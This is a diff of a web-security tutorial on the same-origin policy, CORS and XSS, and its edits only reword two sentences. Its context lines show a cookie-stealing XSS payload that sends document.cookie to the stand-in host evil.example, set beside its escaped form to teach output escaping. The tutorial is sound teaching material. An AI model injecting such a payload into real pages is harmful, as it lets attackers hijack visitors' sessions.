@@ -8,7 +8,7 @@ Your browser runs programs of strangers all the time. What stops `evil.example` 
 
 It may *send* requests to other origins, and embed images, scripts and frames from there. It just may not *read* the answers. Remember this asymmetry, for it explains the rest.
 
-**CORS** (cross-origin resource sharing) *relaxes* the rule. With `Access-Control-Allow-Origin`, the server says who else may read. For risky requests, the browser asks first (**preflight**, an `OPTIONS` request). A CORS error is thus not a fault of the browser. The server has not allowed it. And CORS protects only against browsers; `curl` does not care.
+**CORS** (cross-origin resource sharing) *relaxes* the rule. With `Access-Control-Allow-Origin`, the server says who else may read. For risky requests, the browser asks first (**preflight**, an `OPTIONS` request). So a CORS error is not the browser's fault. The server has not allowed it. And CORS protects only against browsers; `curl` does not care.
 
 ## XSS: foreign script in your page
 
@@ -27,7 +27,7 @@ wrong: <p><script>fetch('//evil.example/?c=' + document.cookie)</script></p>
 right: <p>&lt;script&gt;fetch(&#x27;//evil.example/?c=&#x27; + document.cookie)&lt;/script&gt;</p>
 ```
 
-The script then runs as *your* page, with all rights of whoever is looking at it.
+The script then runs as *your* page, with all the rights of the person looking at it.
 
 - **Stored**: it is in the database and hits every visitor.
 - **Reflected**: it is in a link, and the page repeats it.
